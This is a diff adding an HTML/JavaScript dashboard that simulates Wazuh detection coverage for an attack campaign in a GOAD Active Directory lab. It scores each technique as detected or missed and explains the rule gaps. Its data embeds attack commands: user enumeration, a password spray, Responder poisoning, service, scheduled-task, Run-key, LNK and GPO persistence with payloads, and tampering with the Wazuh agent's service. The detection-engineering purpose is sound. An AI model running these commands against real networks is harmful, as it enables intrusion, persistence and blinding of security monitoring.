+      <line id="line-cb-wazuh" x1="60" y1="230" x2="110" y2="300" stroke="#30363d" stroke-width="1" stroke-dasharray="4 3" opacity=".5"/>
+
+      <!-- Attacker node -->
+      <circle id="node-atk" cx="60" cy="70" r="22" fill="#1a0d10" stroke="#e94560" stroke-width="1.5"/>
+      <text x="60" y="67" text-anchor="middle" font-size="18" fill="#e94560">⚡</text>
+      <text x="60" y="104" text-anchor="middle" class="node-label" fill="#e94560">Attacker</text>
+      <text x="60" y="116" text-anchor="middle" class="node-ip">192.168.56.3</text>
+      <text x="60" y="126" text-anchor="middle" class="node-ip">impacket 0.13.1</text>
+
+      <!-- KINGSLANDING -->
+      <circle id="node-dc" cx="140" cy="185" r="26" fill="#0d1a0d" stroke="#3fb950" stroke-width="1.5"/>
+      <text x="140" y="181" text-anchor="middle" font-size="20" fill="#3fb950">🏰</text>
+      <text x="140" y="224" text-anchor="middle" class="node-label" fill="#3fb950">KINGSLANDING</text>
+      <text x="140" y="236" text-anchor="middle" class="node-ip">192.168.56.10 · DC01</text>
+      <text x="140" y="246" text-anchor="middle" class="node-ip">Win Server 2019 · Enterprise CA</text>
+
+      <!-- WINTERFELL -->
+      <circle id="node-wf" cx="220" cy="195" r="16" fill="#0d131a" stroke="#30363d" stroke-width="1"/>
+      <text x="220" y="192" text-anchor="middle" font-size="13" fill="#555">🏰</text>
+      <text x="220" y="225" text-anchor="middle" class="node-label" fill="#444">WINTERFELL</text>
+      <text x="220" y="235" text-anchor="middle" font-size="8" fill="#333">192.168.56.11</text>
+
+      <!-- CASTELBLACK -->
+      <circle id="node-cb" cx="60" cy="225" r="14" fill="#0d131a" stroke="#30363d" stroke-width="1"/>
+      <text x="60" y="222" text-anchor="middle" font-size="12" fill="#555">🏰</text>
+      <text x="60" y="252" text-anchor="middle" class="node-label" fill="#444">CASTELBLACK</text>
+      <text x="60" y="262" text-anchor="middle" font-size="8" fill="#333">192.168.56.22</text>
+
+      <!-- Wazuh Manager -->
+      <rect id="node-wazuh" x="100" y="300" width="80" height="50" rx="5"
+        fill="#0d1117" stroke="#58a6ff" stroke-width="1.5"/>
+      <text x="140" y="323" text-anchor="middle" font-size="10" fill="#58a6ff">◈ WAZUH</text>
+      <text x="140" y="337" text-anchor="middle" font-size="8" fill="#8b949e">Manager + Indexer</text>
+      <text x="140" y="348" text-anchor="middle" font-size="8" fill="#444">192.168.56.50</text>
+
+      <!-- Legend -->
+      <rect x="10" y="370" width="260" height="44" rx="4" fill="#161b22" stroke="#30363d" stroke-width="1"/>
+      <circle cx="24" cy="383" r="4" fill="#e94560"/>
+      <text x="32" y="387" font-size="9" fill="#8b949e">Attack traffic</text>
+      <circle cx="90" cy="383" r="4" fill="#3fb950"/>
+      <text x="98" y="387" font-size="9" fill="#8b949e">Wazuh agent</text>
+      <circle cx="160" cy="383" r="4" fill="#58a6ff"/>
+      <text x="168" y="387" font-size="9" fill="#8b949e">Log shipping</text>
+      <line x1="12" y1="400" x2="20" y2="400" stroke="#e3b341" stroke-width="1.5" stroke-dasharray="2 2"/>
+      <text x="24" y="404" font-size="9" fill="#8b949e">Rule fired · ~8s lag</text>
+      <text x="130" y="404" font-size="9" fill="#444">59 ground-truth rows</text>
+
+      <!-- animated packet circles (created by JS) -->
+      <g id="packets"></g>
+
+      <!-- alert glow ring on DC -->
+      <circle id="alert-ring" cx="140" cy="185" r="30" fill="none" stroke="#3fb950"
+        stroke-width="0" opacity="0"/>
+    </svg>
+  </div>
+
+  <!-- CENTER -->
+  <div class="center-panel" style="position:relative">
+
+    <!-- idle overlay -->
+    <div class="idle-overlay" id="idleOverlay">
+      <div style="font-size:36px">◈</div>
+      <div class="idle-title">ravens-watch · Detection Simulation</div>
+      <div class="idle-sub">59 ground-truth rows · 8 attack phases · Wazuh 4.14.10</div>
+      <div class="idle-sub" style="color:#444;font-size:11px">sevenkingdoms.local · 192.168.56.0/24</div>
+      <button class="idle-btn" onclick="togglePlay()">▶ Start Simulation</button>
+    </div>
+
+    <!-- phase banner -->
+    <div class="phase-banner">
+      <div class="phase-num" id="phaseNum">—</div>
+      <div>
+        <div class="phase-name" id="phaseName">Waiting…</div>
+        <div class="phase-desc" id="phaseDesc">Press Play to begin the attack campaign</div>
+      </div>
+      <div class="phase-prog">
+        <div id="techCount" style="font-size:12px;color:var(--blue)">— / —</div>
+        <div style="font-size:10px;color:var(--muted);margin-top:2px">techniques</div>
+      </div>
+    </div>
+
+    <!-- coverage snapshot bar — always visible -->
+    <div id="covSnap" style="display:flex;align-items:stretch;gap:0;background:var(--bg);border-bottom:1px solid var(--border);flex-shrink:0;">
+      <div class="csnap-col" id="csnap-goad">
+        <div class="csnap-surf" style="color:var(--blue)">◈ GOAD</div>
+        <div class="csnap-cmp"><span class="csnap-def" id="cs-goad-def">def —</span><span class="csnap-arr">→</span><span class="csnap-cust" id="cs-goad-cust">cust —</span><span class="csnap-gain" id="cs-goad-gain"></span></div>
+      </div>
+      <div class="csnap-sep"></div>
+      <div class="csnap-col" id="csnap-etw">
+        <div class="csnap-surf" style="color:var(--purple)">⚡ ETW</div>
+        <div class="csnap-cmp"><span class="csnap-def" id="cs-etw-def">def —</span><span class="csnap-arr">→</span><span class="csnap-cust" id="cs-etw-cust">cust —</span><span class="csnap-gain" id="cs-etw-gain"></span></div>
+      </div>
+      <div class="csnap-sep"></div>
+      <div class="csnap-col" id="csnap-lolbas">
+        <div class="csnap-surf" style="color:#bc8cff">⬛ LOLBAS</div>
+        <div class="csnap-cmp"><span class="csnap-def" id="cs-lolbas-def">def —</span><span class="csnap-arr">→</span><span class="csnap-cust" id="cs-lolbas-cust">cust —</span><span class="csnap-gain" id="cs-lolbas-gain"></span></div>
+      </div>
+      <div class="csnap-sep"></div>
+      <div class="csnap-col" style="cursor:pointer;border-left:2px solid transparent" onclick="switchMetricsTab('cats')" title="Open categories browser">
+        <div class="csnap-surf" style="color:var(--muted)">⊞ CATEGORIES</div>
+        <div class="csnap-cmp" style="color:#555;font-size:9px">click to browse →</div>
+      </div>
+    </div>
+
+    <!-- technique card -->
+    <div class="technique-card" id="techCard">
+      <div class="tc-header">
+        <span class="tc-mitre" id="tcMitre">—</span>
+        <span class="tc-verdict pending" id="tcVerdict">PENDING</span>
+      </div>
+      <div style="display:flex;align-items:center;flex-wrap:wrap;gap:4px;margin-bottom:6px">
+        <span class="tc-chain" id="tcChain">—</span>
+        <span id="tcCategory" style="font-size:9px;padding:1px 7px;border-radius:3px;border:1px solid #333;color:#666">—</span>
+      </div>
+      <div class="tc-name" id="tcName">Awaiting attack phase…</div>
+
+      <!-- detection pipeline -->
+      <div class="tc-pipeline" id="tcPipeline" style="display:grid;grid-template-columns:1fr 14px 1fr 14px 1fr 14px 1fr;align-items:center;gap:0;margin:10px 0 0 0;background:var(--bg);border:1px solid var(--border);border-radius:5px;padding:8px 6px;">
+        <div class="pip-step">
+          <div class="pip-step-icon">⚡</div>
+          <div class="pip-step-label">Tool</div>
+          <div class="pip-step-val muted" id="pipTool">—</div>
+        </div>
+        <div class="pip-arrow" style="text-align:center;color:#333;font-size:11px">→</div>
+        <div class="pip-step">
+          <div class="pip-step-icon">📋</div>
+          <div class="pip-step-label">Telemetry</div>
+          <div class="pip-step-val info" id="pipEvent">—</div>
+        </div>
+        <div class="pip-arrow" style="text-align:center;color:#333;font-size:11px">→</div>
+        <div class="pip-step">
+          <div class="pip-step-icon">◈</div>
+          <div class="pip-step-label">Rule</div>
+          <div class="pip-step-val" id="pipRule">—</div>
+        </div>
+        <div class="pip-arrow" style="text-align:center;color:#333;font-size:11px">→</div>
+        <div class="pip-step">
+          <div class="pip-step-icon" id="pipResultIcon">?</div>
+          <div class="pip-step-label">Result</div>
+          <div class="pip-step-val" id="pipResult">—</div>
+        </div>
+      </div>
+
+      <!-- command block -->
+      <div class="tc-cmd" id="tcCmd">awaiting technique…</div>
+
+      <div style="display:grid;grid-template-columns:1fr 1fr 80px;gap:10px;margin-top:8px;align-items:start">
+        <div class="tc-col">
+          <div class="tc-col-label">Raw telemetry</div>
+          <div class="tc-col-val" id="tcTelemetry">—</div>
+        </div>
+        <div class="tc-col">
+          <div class="tc-col-label">Custom rule</div>
+          <div class="tc-col-val" id="tcRule"><span class="rule-tag none">none</span></div>
+        </div>
+        <div class="tc-col">
+          <div class="tc-col-label">Test row</div>
+          <div class="tc-col-val" id="tcRow" style="color:var(--muted)">—</div>
+        </div>
+      </div>
+
+      <!-- gap callout (shown for FN only) -->
+      <div class="tc-gap" id="tcGap">
+        <div class="tc-gap-title">◈ Detection gap — why it was missed</div>
+        <div id="tcGapText">—</div>
+      </div>
+
+      <!-- comparison row: Default Wazuh vs Custom -->
+      <div class="tc-compare" id="tcCompare">
+        <div class="tc-compare-col default-col">
+          <div class="tc-compare-label default-label">⬜ Default Wazuh</div>
+          <div id="defVerdictBadge" class="tc-compare-verdict" style="background:rgba(136,136,136,.1);color:#555;border:1px solid #333">—</div>
+          <div class="tc-compare-rule" id="defRuleNote">stock rules only</div>
+        </div>
+        <div class="tc-compare-col custom-col">
+          <div class="tc-compare-label custom-label">◈ ravens-watch</div>
+          <div id="custVerdictBadge" class="tc-compare-verdict" style="background:rgba(136,136,136,.1);color:#555;border:1px solid #333">—</div>
+          <div class="tc-compare-rule" id="custRuleNote">custom rule</div>
+        </div>
+      </div>
+      <div class="scan-line" id="scanLine"></div>
+    </div>
+
+    <!-- alert feed -->
+    <div class="alert-feed" id="alertFeed">
+      <div style="text-align:center;color:#333;font-size:11px;padding:20px">
+        — alert feed will populate during simulation —
+      </div>
+    </div>
+  </div>
+
+  <!-- METRICS -->
+  <div class="metrics-panel">
+    <!-- tab strip -->
+    <div class="metrics-tab-strip">
+      <button class="mtab active" id="tabStats" onclick="switchMetricsTab('stats')">
+        <span class="mtab-badge">①</span> Stats
+      </button>
+      <button class="mtab" id="tabCats" onclick="switchMetricsTab('cats')">
+        <span class="mtab-badge">②</span> Categories
+      </button>
+      <button class="mtab" id="tabMitre" onclick="switchMetricsTab('mitre')">
+        <span class="mtab-badge">③</span> MITRE
+      </button>
+    </div>
+
+    <!-- STATS TAB -->
+    <div id="metricsStats">
+
+      <!-- Wazuh identity banner -->
+      <div style="padding:10px 14px;border-bottom:1px solid var(--border);background:linear-gradient(180deg,rgba(88,166,255,.06),transparent)">
+        <div style="display:flex;align-items:center;gap:8px">
+          <div style="width:28px;height:28px;border-radius:7px;background:rgba(88,166,255,.12);border:1px solid rgba(88,166,255,.25);display:grid;place-items:center;font-size:14px;flex:0 0 auto">◈</div>
+          <div>
+            <div style="font-size:12px;font-weight:800;color:var(--text);letter-spacing:-.2px">Wazuh <span style="color:var(--blue)">4.14.10</span> · Detection Scorecard</div>
+            <div style="font-size:10px;color:var(--muted);margin-top:1px">sevenkingdoms.local · GOAD AD lab · KINGSLANDING</div>
+          </div>
+        </div>
+        <div style="display:flex;gap:5px;margin-top:8px;flex-wrap:wrap">
+          <div style="flex:1;min-width:0;background:rgba(233,69,96,.08);border:1px solid rgba(233,69,96,.25);border-radius:7px;padding:6px 8px">
+            <div style="font-family:var(--mono);font-size:13px;font-weight:800;color:var(--red)">0 / 59</div>
+            <div style="font-size:9px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px;margin-top:2px">Stock Wazuh<br>actionable (≥ lvl 10)</div>
+          </div>
+          <div style="display:flex;align-items:center;color:#444;font-size:16px;padding:0 2px">→</div>
+          <div style="flex:1;min-width:0;background:rgba(63,185,80,.08);border:1px solid rgba(63,185,80,.25);border-radius:7px;padding:6px 8px">
+            <div style="font-family:var(--mono);font-size:13px;font-weight:800;color:var(--green)" id="wazuhCustomCount">0 / 59</div>
+            <div style="font-size:9px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px;margin-top:2px">Custom ruleset<br>ravens-watch</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Outcome bar -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Outcome at a glance</div>
+        <div class="outbar" id="outbar">
+          <div class="ob ob-empty" id="ob-empty">▶ Play to begin</div>
+          <div class="ob ob-tp" id="ob-tp" style="flex:0;display:none"></div>
+          <div class="ob ob-fn" id="ob-fn" style="flex:0;display:none"></div>
+          <div class="ob ob-fp" id="ob-fp" style="flex:0;display:none"></div>
+          <div class="ob ob-tn" id="ob-tn" style="flex:0;display:none"></div>
+        </div>
+        <div style="display:flex;gap:8px 14px;flex-wrap:wrap;font-size:10px;color:var(--muted);margin-top:7px">
+          <span style="display:inline-flex;align-items:center;gap:5px"><i style="width:9px;height:9px;border-radius:2px;background:var(--green);display:inline-block"></i>TP detected</span>
+          <span style="display:inline-flex;align-items:center;gap:5px"><i style="width:9px;height:9px;border-radius:2px;background:var(--red);display:inline-block"></i>FN missed</span>
+          <span style="display:inline-flex;align-items:center;gap:5px"><i style="width:9px;height:9px;border-radius:2px;background:var(--amber);display:inline-block"></i>FP false alert</span>
+          <span style="display:inline-flex;align-items:center;gap:5px"><i style="width:9px;height:9px;border-radius:2px;background:var(--blue);display:inline-block"></i>TN correct silence</span>
+        </div>
+      </div>
+
+      <!-- Confusion matrix — 4 tally tiles -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Confusion Matrix</div>
+        <div class="tally-grid">
+          <div class="tl-cell tl-tp"><div class="tl-n" id="matTP">0</div><div class="tl-l">TP · Alert Fired</div></div>
+          <div class="tl-cell tl-fn"><div class="tl-n" id="matFN">0</div><div class="tl-l">FN · Missed</div></div>
+          <div class="tl-cell tl-fp"><div class="tl-n" id="matFP">0</div><div class="tl-l">FP · False Alert</div></div>
+          <div class="tl-cell tl-tn"><div class="tl-n" id="matTN">0</div><div class="tl-l">TN · Silence</div></div>
+        </div>
+      </div>
+
+      <!-- Detection metrics — 4 stat tiles -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Detection Metrics</div>
+        <div class="stat-tiles">
+          <div class="stat-tile"><div class="stat-n recall-val" id="scoreRecall">—</div><div class="stat-l">Recall</div></div>
+          <div class="stat-tile"><div class="stat-n precision-val" id="scorePrec">—</div><div class="stat-l">Prec.</div></div>
+          <div class="stat-tile"><div class="stat-n fpr-val" id="scoreFPR">—</div><div class="stat-l">FPR</div></div>
+          <div class="stat-tile"><div class="stat-n f1-val" id="scoreF1">—</div><div class="stat-l">F1</div></div>
+        </div>
+      </div>
+
+      <!-- Coverage lift — Default vs Custom -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Default Wazuh vs Custom Ruleset</div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:5px;margin-bottom:10px">
+          <div class="tl-cell" style="border-color:rgba(136,136,136,.3)">
+            <div style="font-family:var(--mono);font-size:18px;font-weight:800;color:var(--muted)" id="deltaTP">+0</div>
+            <div class="tl-l">Extra TPs gained</div>
+          </div>
+          <div class="tl-cell" style="border-color:rgba(227,179,65,.3)">
+            <div style="font-family:var(--mono);font-size:18px;font-weight:800;color:var(--amber)" id="deltaFP">+0</div>
+            <div class="tl-l">Extra FPs (cost)</div>
+          </div>
+        </div>
+        <div class="liftrow">
+          <div class="ll">Default Wazuh</div>
+          <div class="lt"><i id="defRecallBar" style="width:0;background:#555"></i></div>
+          <div class="lv" id="defRecallLbl" style="color:var(--muted)">—</div>
+        </div>
+        <div class="liftrow">
+          <div class="ll">Custom rules</div>
+          <div class="lt"><i id="custRecallBar" style="width:0;background:linear-gradient(90deg,rgba(63,185,80,.6),var(--green))"></i></div>
+          <div class="lv" id="custRecallLbl" style="color:var(--green)">—</div>
+        </div>
+      </div>
+
+      <!-- Alert volume -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Alert Volume</div>
+        <div class="alert-counter">
+          <div><div class="counter-big" id="alertTotal">0</div><div class="counter-label">total alerts</div></div>
+          <div style="text-align:right"><div style="font-size:11px;color:var(--muted)">Top rule</div><div style="font-size:12px;color:var(--red);margin-top:2px" id="topRule">—</div></div>
+        </div>
+        <div class="counter-breakdown" id="alertBreakdown">
+          <div class="cb-row"><span class="cb-label">Attack-attributed</span><span class="cb-val" id="cntAttack">0</span></div>
+          <div class="cb-row"><span class="cb-label">Benign-attributed</span><span class="cb-val" id="cntBenign">0</span></div>
+          <div class="cb-row"><span class="cb-label">Background noise</span><span class="cb-val" id="cntNoise" style="color:var(--red)">0</span></div>
+        </div>
+      </div>
+
+      <!-- Live category breakdown -->
+      <div class="ms-sec">
+        <div class="ms-hdr">Why Missed · Live</div>
+        <div id="catLiveList" style="margin-top:4px"></div>
+      </div>
+
+      <!-- Rule firings -->
+      <div class="ms-sec" style="border-bottom:none">
+        <div class="ms-hdr">Rule Firings</div>
+        <div class="rule-log" id="ruleLog"></div>
+      </div>
+
+    </div><!-- /metricsStats -->
+
+    <!-- CATEGORIES TAB -->
+    <div id="metricsCats">
+      <!-- filter strip -->
+      <div class="cat-filter-strip" id="catFilterStrip">
+        <span class="cfs-label">Surface</span>
+        <button class="cat-filter-btn active" data-cat="all" onclick="filterCats('all')">All</button>
+        <button class="cat-filter-btn goad-btn" data-cat="goad" onclick="filterCats('goad')">GOAD</button>
+        <button class="cat-filter-btn etw-btn" data-cat="etw" onclick="filterCats('etw')">ETW</button>
+        <button class="cat-filter-btn lolbas-btn" data-cat="lolbas" onclick="filterCats('lolbas')">LOLBAS</button>
+        <div class="cfs-sep"></div>
+        <span class="cfs-label">Outcome</span>
+        <button class="cat-filter-btn" data-cat="Detected" onclick="filterCats('Detected')">Detected</button>
+        <button class="cat-filter-btn" data-cat="Rule Defect" onclick="filterCats('Rule Defect')">Rule Defect</button>
+        <button class="cat-filter-btn" data-cat="Telemetry Gap" onclick="filterCats('Telemetry Gap')">Telem. Gap</button>
+        <button class="cat-filter-btn" data-cat="No Coverage" onclick="filterCats('No Coverage')">No Coverage</button>
+        <button class="cat-filter-btn" data-cat="FP" onclick="filterCats('FP')">FP</button>
+        <button class="cat-filter-btn" data-cat="Excluded" onclick="filterCats('Excluded')">Excluded</button>
+      </div>
+      <!-- category groups (populated by renderCategories) -->
+      <div id="catBrowseContent"></div>
+    </div><!-- /metricsCats -->
+
+    <!-- MITRE ATT&CK TAB -->
+    <div id="metricsMitre" style="display:none;overflow-y:auto;flex:1;min-height:0;padding:0">
+      <div id="mitreBrowseContent"></div>
+    </div><!-- /metricsMitre -->
+  </div>
+
+</main>
+
+<!-- PROGRESS -->
+<div class="progress-bar-container">
+  <div class="prog-label" id="progLabel">Campaign 0%</div>
+  <div class="prog-track"><div class="prog-fill" id="progFill"></div></div>
+  <div class="prog-count" id="progCount">0 / 48</div>
+</div>
+
+<script>
+// ═══════════════════════════════════════════════════════════════════════
+// SIMULATION DATA — derived from the engagement ground truth
+// ═══════════════════════════════════════════════════════════════════════
+const PHASES = [
+  {num:1, name:"Reconnaissance & Initial Access", desc:"Kerberos enum, RID cycling, password spray, LDAP flood, LLMNR bait"},
+  {num:2, name:"Persistence", desc:"Scheduled task, service install, Run key, service binPath, GPO SYSTEM task, LNK shortcut"},
+  {num:3, name:"Privilege Escalation & Domain Dominance", desc:"Domain Admins, GPO, RBCD, shadow credential, DACL DCSync grant, AdminSDHolder"},
+  {num:4, name:"Credential Access", desc:"DCSync, AS-REP, Kerberoast, LSASS dump, PS credential tooling, Silver Ticket"},
+  {num:5, name:"Defense Evasion & Execution", desc:"Defender off, audit tamper, ETW/WMI blind spots, encoded PS, LOLBAS, reverse SSH"},
+  {num:6, name:"ADCS & Certificate Abuse", desc:"CA key export, ESC7 attempt, forged golden ticket"},
+  {num:7, name:"Benign Baseline", desc:"10 admin actions to measure false-positive rate"},
+  {num:8, name:"Sensor Evasion & SIEM Integrity", desc:"Agent stop, rogue agent enrolment, logman/wevtutil RULE_MISS, WMI persistence"},
+];
+
+// verdict: tp / fp / fn / tn / excl
+// defVerdict: what DEFAULT Wazuh (stock rules, no custom) would have produced
+// defNote: why default misses or catches it
+const TECHNIQUES = [
+// category: "Telemetry Gap" | "Rule Defect" | "No Coverage" | "Detected" | "FP" | "Excluded" | "Prevented"
+// chain: kill chain reference from Chain of Attack notes
+// tool: offensive tool used
+// cmd: example command
+// why: human-readable explanation shown in the gap callout
+
+  // Phase 1 — Recon
+  {phase:1,row:1,  label:"mal",mitre:"T1087.002",name:"Kerberos User Enumeration",
+   telemetry:"EID 4768 ×28",  rule:"100340",lvl:10, verdict:"tp",  alerts:8,
+   tool:"kerbrute / GetNPUsers.py", cmd:"kerbrute userenum --dc 192.168.56.10 -d sevenkingdoms.local users.txt",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"4768 not in stock Windows rules; pattern-matched by custom 100340",
+   why:"Custom rule 100340 detects the AS-REQ burst by keying on EID 4768 volume. Stock Wazuh has no 4768 rule.",
+   desc:"PHASE12: username enumeration via AS-REQ — 28 TGT requests revealed valid accounts"},
+
+  {phase:1,row:2,  label:"mal",mitre:"T1087.002",name:"RID Cycling (SAMR)",
+   telemetry:"EID 4625 ×7",   rule:"100374",lvl:13, verdict:"tp",  alerts:6,
+   tool:"lookupsid.py (impacket)", cmd:"lookupsid.py sevenkingdoms.local/vagrant:[REDACTED]@192.168.56.10",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"Frequency threshold on 4625 is a custom correlation — stock rule is a single-event check",
+   why:"lookupsid.py cycles RIDs 500–2000 to enumerate all users/groups. EID 4625 fires per lookup; custom rule 100374 correlates the burst.",
+   desc:"PHASE15B: RID cycling via SAMR authentication failures — full domain user/group enumeration"},
+
+  {phase:1,row:3,  label:"mal",mitre:"T1110.003",name:"Password Spray",
+   telemetry:"EID 4625 ×7",   rule:"100374",lvl:13, verdict:"tp",  alerts:6,
+   tool:"sprayhound / crackmapexec", cmd:"crackmapexec smb 192.168.56.10 -u users.txt -p '<REDACTED>'",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"Low-and-slow spread avoids stock lockout threshold; custom 100374 catches it",
+   why:"1 attempt per user keeps below lockoutThreshold=5. Custom 100374 correlates failures across users in a time window; stock rule only checks per-user count.",
+   desc:"PHASE15B: low-and-slow spray — 1 attempt/user, stays below lockout, crosses custom frequency threshold"},
+
+  {phase:1,row:17, label:"mal",mitre:"T1087.002",name:"Recon: net user /domain",
+   telemetry:"EID 4688 ×25",  rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"net.exe (built-in)", cmd:"net user /domain && net group 'Domain Admins' /domain",
+   chain:"Pre-Chain", category:"No Coverage", defVerdict:"fn",
+   defNote:"No default or custom rule keys on net.exe /domain args",
+   why:"net.exe /domain uses LDAP but logs only as a process creation (EID 4688). No rule inspects the command line for /domain enumeration. Fix: add EID 4688 rule matching net.exe with /domain arg.",
+   desc:"net user /domain produced full user list — 25 events, zero alerts; built-in Windows binary"},
+
+  {phase:1,row:24, label:"mal",mitre:"T1087.002",name:"LDAP Search Flood",
+   telemetry:"EID 1644 ×686", rule:"100354",lvl:13, verdict:"tp",  alerts:35,
+   tool:"ldapsearch / BloodHound", cmd:"ldapsearch -H ldap://192.168.56.10 -b 'DC=sevenkingdoms,DC=local' '(objectClass=*)'",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"EID 1644 (LDAP diagnostics) not forwarded in default Windows config; custom 100354 targets it",
+   why:"EID 1644 is generated by the DC's LDAP diagnostic channel only when enabled. Custom 100354 catches expensive search patterns. Stock Wazuh never configured for 1644.",
+   desc:"PHASE13: 686 LDAP searches, 35 alerts — BloodHound-style full directory dump"},
+
+  {phase:1,row:26, label:"mal",mitre:"T1557.001",name:"LLMNR / NBT-NS Bait",
+   telemetry:"Sysmon 22 ×159",rule:"100231",lvl:13, verdict:"tp",  alerts:82,
+   tool:"Responder.py", cmd:"python Responder.py -I eth0 -rdw",
+   chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
+   defNote:"Sysmon DNS event (EID 22) not covered by any stock Wazuh rule",
+   why:"Responder broadcasts LLMNR/NBT-NS responses to poison name resolution. Sysmon EID 22 (DNS Query) captures each victim query. Rule 100231 fires on suspicious broadcast responses.",
+   desc:"LLMNR/NBT-NS bait via Responder — 159 Sysmon DNS events, 82 alerts; harvested NTLMv2 hashes"},
+
+  // Phase 2 — Persistence
+  {phase:2,row:4,  label:"mal",mitre:"T1136.001",name:"User Creation",
+   telemetry:"EID 4720 ×2",   rule:"100144",lvl:9,  verdict:"tp",  alerts:2,
+   tool:"net.exe / New-ADUser", cmd:"net user eviluser P@ssw0rd123! /add /domain",
+   chain:"Chain 6", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has win_user_creation rule for EID 4720 — both detect, custom adds context",
+   why:"EID 4720 fires on every AD user creation. Both stock and custom rules catch this. Custom 100144 adds higher severity and links to 4728 group adds for correlation.",
+   desc:"New AD account created: eviluser — EID 4720 fired on KINGSLANDING, both stock and custom detected"},
+
+  {phase:2,row:8,  label:"mal",mitre:"T1543.003",name:"Service Install",
+   telemetry:"EID 4697 ×1",   rule:"100195",lvl:11, verdict:"tp",  alerts:8,
+   tool:"sc.exe / New-Service", cmd:"sc.exe create EvilSvc binPath= 'C:\\Windows\\Temp\\payload.exe' start= auto",
+   chain:"Chain 6", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has rule for EID 4697 service install — both detect",
+   why:"EID 4697 (New Service Installed) fires on every service creation. Both stock and custom rules fire. Custom 100195 also monitors for suspicious service binary paths.",
+   desc:"Persistence: service EvilSvc installed via sc.exe — EID 4697 generated, 8 alerts across rule correlation"},
+
+  {phase:2,row:9,  label:"mal",mitre:"T1053.005",name:"Scheduled Task Persistence",
+   telemetry:"EID 4698 ×1",   rule:"100192",lvl:10, verdict:"tp",  alerts:1,
+   tool:"schtasks.exe / Register-ScheduledTask", cmd:"schtasks /create /tn 'WindowsUpdate' /tr 'C:\\Temp\\payload.exe' /sc onlogon /ru SYSTEM",
+   chain:"Chain 6", category:"Detected", defVerdict:"tp",
+   defNote:"Stock Wazuh has win_schedule_task rule for EID 4698 — both detect",
+   why:"EID 4698 fires on scheduled task creation. Both stock and custom detect. Custom 100192 also correlates SYSTEM-run tasks with suspicious binary paths.",
+   desc:"Scheduled task 'WindowsUpdate' created as SYSTEM — EID 4698 fired; both stock and custom rules detected"},
+
+  {phase:2,row:49, label:"mal",mitre:"T1547.009",name:"LNK Shortcut Persistence",
+   telemetry:"Sysmon 11 ×6 + EID 4688 ×3", rule:"100220",lvl:10, verdict:"tp", alerts:4,
+   tool:"PowerShell / $WshShell.CreateShortcut", cmd:"$s=$WshShell.CreateShortcut('%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\upd.lnk'); $s.TargetPath='C:\\Temp\\payload.exe'; $s.Save()",
+   chain:"Chain 3", category:"Detected", defVerdict:"fn",
+   defNote:"LNK file creation in Startup via Sysmon 11 — no stock rule for shortcut-based persistence",
+   why:"Creating a .lnk shortcut in the Startup folder ensures execution on next logon. Sysmon EID 11 (FileCreate) records it. No stock Wazuh rule covers Startup LNK creation; custom 100220 does.",
+   desc:"LNK shortcut in Startup folder: Sysmon 11 file-create + EID 4688 on target execution"},
+
+  // Phase 2 — Silent persistence extras
+  {phase:2,row:51, label:"mal",mitre:"T1547.001",name:"Registry Run Key",
+   telemetry:"EID 13 ×47451",  rule:"100194",lvl:11, verdict:"fn",  alerts:0,
+   tool:"PowerShell Set-ItemProperty", cmd:"Set-ItemProperty HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run -Name Updater -Value 'C:\\Temp\\payload.exe'",
+   chain:"Chain 3a", category:"Rule Defect", defVerdict:"fn",
+   defNote:"No default rule for Sysmon 13; custom 100194 regex double-escapes so it never matches HKCU\\\\CurrentVersion\\\\Run paths",
+   why:"BUG IN RULE 100194: Wazuh stores registry paths double-escaped (\\\\CurrentVersion\\\\Run) but the regex is written as \\CurrentVersion\\Run — it never matches. 66,325 registry events exist, 0 matches. Fix: escape the backslashes in the regex.",
+   desc:"CHAIN3a: 100194 double-escape bug — the registry key was written and confirmed, but the regex never fires"},
+
+  {phase:2,row:52, label:"mal",mitre:"T1053.005",name:"GPO SYSTEM Scheduled Task (domain-wide)",
+   telemetry:"Sysmon FIM ×0",  rule:"100126",lvl:14, verdict:"fn",  alerts:0,
+   tool:"PowerShell Set-Content to SYSVOL", cmd:"Set-Content '\\\\sevenkingdoms.local\\sysvol\\{31B2F340-...}\\ScheduledTasks\\ScheduledTasks.xml' -Value '<ImmediateTaskV2 runAs=SYSTEM>'",
+   chain:"Chain 3b", category:"Telemetry Gap", defVerdict:"fn",
+   defNote:"No FIM stanza watching SYSVOL; 100126 requires if_sid=550 FIM input that never fires",
+   why:"Both Default Domain Policy and Default DC Policy SYSVOL shares were writable by vagrant. Rule 100126 needs Wazuh FIM (if_sid=550) watching SYSVOL — but no FIM stanza exists for \\\\...\\sysvol. The write succeeded and produced domain-wide SYSTEM execution. Fix: add <directories check_all='yes'>\\\\...\\sysvol</directories> to ossec.conf.",
+   desc:"CHAIN3b: GPO SYSTEM task written to SYSVOL — both DDP and DDCP were writable; only 92307 lvl3 noted a registry diff"},
+
+  {phase:2,row:53, label:"mal",mitre:"T1543.003",name:"Service binPath Repoint (WazuhSvc)",
+   telemetry:"EID 4657 ×0",    rule:"100149",lvl:11, verdict:"fn",  alerts:0,
+   tool:"sc.exe config", cmd:"sc.exe config WazuhSvc binPath= 'C:\\Windows\\System32\\cmd.exe /c echo svcmod'",
+   chain:"Chain 3c", category:"Telemetry Gap", defVerdict:"fn",
+   defNote:"sc.exe config writes HKLM\\Services\\*\\ImagePath as EID 4657 (registry value set with old value); 4657 never ships from this host — zero rule tier above lvl 3 has any witness",
